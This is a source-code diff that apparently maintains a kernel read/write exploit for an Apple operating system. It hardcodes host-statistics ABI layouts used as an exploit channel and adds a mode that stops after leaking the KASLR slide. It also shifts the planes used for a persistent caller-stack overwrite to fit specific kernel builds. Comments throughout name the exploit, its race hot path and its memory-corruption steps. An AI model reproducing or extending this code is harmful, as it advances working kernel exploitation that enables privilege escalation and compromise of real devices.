@@ -94,6 +94,13 @@ static const NSUInteger kBulkReadPollLimit = 524288;
 static const uint64_t kBulkReadSessionLimitMilliseconds =
     30ULL * 60ULL * 1000ULL;
 static const size_t kObservedWriteBufferLimit = 1U << 20;
+// HOST_VM_INFO64 ABI layout used by the supported 27.x kernels.  Keep it
+// explicit instead of relying on the SDK header: older Xcode SDKs describe a
+// shorter vm_statistics64 structure, while the kernel still ports 0x68 words.
+enum {
+    kKRWHostVMInfo64Count = 0x68,
+    kKRWHostVMInfo64Size = 0x1a0,
+};
 
 // The H18 carrier has one native subtype-2 type-1 descriptor in each
 // procedure.  The redirect maps are a common t0/terminal pair at record 9;
@@ -114,12 +121,9 @@ static const NSUInteger kMaxWriteValueLowOffsets[3] = {
     0x6aa8, 0x5cc8, 0x4ca0,
 };
 
-_Static_assert(sizeof(vm_statistics64_data_t) == 0x1a0,
-               "24B156 HOST_VM_INFO64 layout changed");
-_Static_assert(HOST_VM_INFO64_COUNT == 0x68,
-               "24B156 HOST_VM_INFO64 count changed");
-_Static_assert(HOST_EXTMOD_INFO64_COUNT == 0x0c,
-               "HOST_EXTMOD_INFO64 count changed");
+_Static_assert(kKRWHostVMInfo64Count * sizeof(uint32_t) ==
+                   kKRWHostVMInfo64Size,
+               "HOST_VM_INFO64 layout changed");
 
 static BOOL IsCanonicalKernelAddress(uint64_t address) {
     // Kernel MTE logical tags occupy bits 59:56. Normalize only that nibble
@@ -373,20 +377,20 @@ static NSData *HostVMInfo64Copy(NSUInteger calls,
                                 kern_return_t *lastReturn,
                                 mach_msg_type_number_t *lastCount) {
     if (calls == 0) calls = 1;
-    vm_statistics64_data_t stats = {0};
+    uint32_t stats[kKRWHostVMInfo64Count] = {0};
     kern_return_t kr = KERN_FAILURE;
     mach_msg_type_number_t count = 0;
     for (NSUInteger i = 0; i < calls; ++i) {
-        memset(&stats, 0, sizeof(stats));
-        count = HOST_VM_INFO64_COUNT;
+        memset(stats, 0, sizeof(stats));
+        count = kKRWHostVMInfo64Count;
         kr = host_statistics64(mach_host_self(), HOST_VM_INFO64,
-                               (host_info64_t)&stats, &count);
-        if (kr != KERN_SUCCESS || count != HOST_VM_INFO64_COUNT) break;
+                               (host_info64_t)stats, &count);
+        if (kr != KERN_SUCCESS || count != kKRWHostVMInfo64Count) break;
     }
     if (lastReturn) *lastReturn = kr;
     if (lastCount) *lastCount = count;
-    if (kr != KERN_SUCCESS || count != HOST_VM_INFO64_COUNT) return nil;
-    return [NSData dataWithBytes:&stats length:sizeof(stats)];
+    if (kr != KERN_SUCCESS || count != kKRWHostVMInfo64Count) return nil;
+    return [NSData dataWithBytes:stats length:sizeof(stats)];
 }
 
 // Allocation-free variant for the race hot path: the exploit's own ANE churn
@@ -398,7 +402,7 @@ static kern_return_t HostStatisticsFill(host_flavor_t flavor,
                                         NSUInteger calls,
                                         uint32_t *out,
                                         mach_msg_type_number_t *lastCount) {
-    if (expectedCount == 0 || expectedCount > HOST_VM_INFO64_COUNT) {
+    if (expectedCount == 0 || expectedCount > kKRWHostVMInfo64Count) {
         return KERN_FAILURE;
     }
     if (calls == 0) calls = 1;
@@ -420,8 +424,8 @@ static NSData *HostStatisticsCacheCopy(host_flavor_t flavor,
                                        NSUInteger calls,
                                        kern_return_t *lastReturn,
                                        mach_msg_type_number_t *lastCount) {
-    if (expectedCount == 0 || expectedCount > HOST_VM_INFO64_COUNT) return nil;
-    uint32_t words[HOST_VM_INFO64_COUNT] = {0};
+    if (expectedCount == 0 || expectedCount > kKRWHostVMInfo64Count) return nil;
+    uint32_t words[kKRWHostVMInfo64Count] = {0};
     mach_msg_type_number_t count = 0;
     kern_return_t kr = HostStatisticsFill(flavor, expectedCount, calls, words,
                                           &count);
@@ -1461,6 +1465,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 code:12 error:error];
         }
     }
+    const BOOL neededDisclosure = !haveSlide;
     if (!haveSlide) {
         NSArray<NSString *> *arguments = NSProcessInfo.processInfo.arguments;
         unsigned timeoutSeconds = 60;
@@ -1548,13 +1553,16 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             Hex64(slide), Hex64(base)]];
     }
 
-    if (_kaslrOnly) {
+    const BOOL safeKASLRFirst =
+        neededDisclosure && getenv("KRW_SAFE_KASLR_FIRST") != NULL;
+    if (_kaslrOnly || safeKASLRFirst) {
         _suppressLogging = NO;
         self.slide = slide;
         self.runtimeKernelBase = base;
         self.staged = YES;
         [self emit:[NSString stringWithFormat:
-            @"KASLR ONLY PASS slide=%@ base=%@",
+            @"%@ slide=%@ base=%@",
+            safeKASLRFirst ? @"KASLR SAFE PASS" : @"KASLR ONLY PASS",
             Hex64(slide), Hex64(base)]];
         return YES;
     }
@@ -1939,12 +1947,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         dispatch_group_async(keepalive,
                              dispatch_get_global_queue(
                                  QOS_CLASS_USER_INITIATED, 0), ^{
-            vm_statistics64_data_t stats;
+            uint32_t stats[kKRWHostVMInfo64Count];
             while (gKRWZeroRelayKeepalive) {
-                memset(&stats, 0, sizeof(stats));
-                mach_msg_type_number_t count = HOST_VM_INFO64_COUNT;
+                memset(stats, 0, sizeof(stats));
+                mach_msg_type_number_t count = kKRWHostVMInfo64Count;
                 host_statistics64(mach_host_self(), HOST_VM_INFO64,
-                                  (host_info64_t)&stats, &count);
+                                  (host_info64_t)stats, &count);
                 usleep(40 * 1000);
             }
         });
@@ -3210,8 +3218,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // H18 reloads it from main-sp+0xd8.  Each output plane advances four
     // bytes, so the persistent caller-stack overwrite moves back two planes
     // on H18.  The callee-saved x22/x19 lanes remain 97/98 and 103/104.
-    const BOOL h18ExactLayout = _profile->zeroMapCount == 2;
-    const uint32_t callerProcedureLowPlane = h18ExactLayout ? 163 : 165;
+    // The 24A446/24A94425 caller frames keep the x19 slot at +0xd8 instead
+    // of +0xe0, so the persistent caller-stack overwrite moves back two
+    // planes.  This layout shift is not tied to the H18 two-pair zero graph.
+    const BOOL shiftedCallerStack =
+        _profile->zeroMapCount == 2 ||
+        _profile->readPostObjectLinkOffset != 0;
+    const uint32_t callerProcedureLowPlane = shiftedCallerStack ? 163 : 165;
     const uint32_t callerProcedureHighPlane =
         callerProcedureLowPlane + 1;
     BOOL patched =
@@ -4000,8 +4013,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _profile->bulkReadAckDataBase == 0 ||
         _profile->bulkReadAckFlavor == 0 ||
         _profile->bulkReadAckCount == 0 ||
-        _profile->bulkReadCount > HOST_VM_INFO64_COUNT ||
-        _profile->bulkReadAckCount > HOST_VM_INFO64_COUNT ||
+        _profile->bulkReadCount > kKRWHostVMInfo64Count ||
+        _profile->bulkReadAckCount > kKRWHostVMInfo64Count ||
         windowSize != 16 || ackWindowSize < sizeof(uint64_t) ||
         ackWindowSize > kKernelPageSize ||
         __builtin_add_overflow(_profile->bulkReadControlBase,
@@ -4402,7 +4415,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             return NO;
         }
 
-        uint32_t words[HOST_VM_INFO64_COUNT] = {0};
+        uint32_t words[kKRWHostVMInfo64Count] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = HostStatisticsFill(
             _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
@@ -4456,7 +4469,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             return [self fail:@"observed write poll limit reached"
                              code:87 error:error];
         }
-        uint32_t words[HOST_VM_INFO64_COUNT] = {0};
+        uint32_t words[kKRWHostVMInfo64Count] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = HostStatisticsFill(
             _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
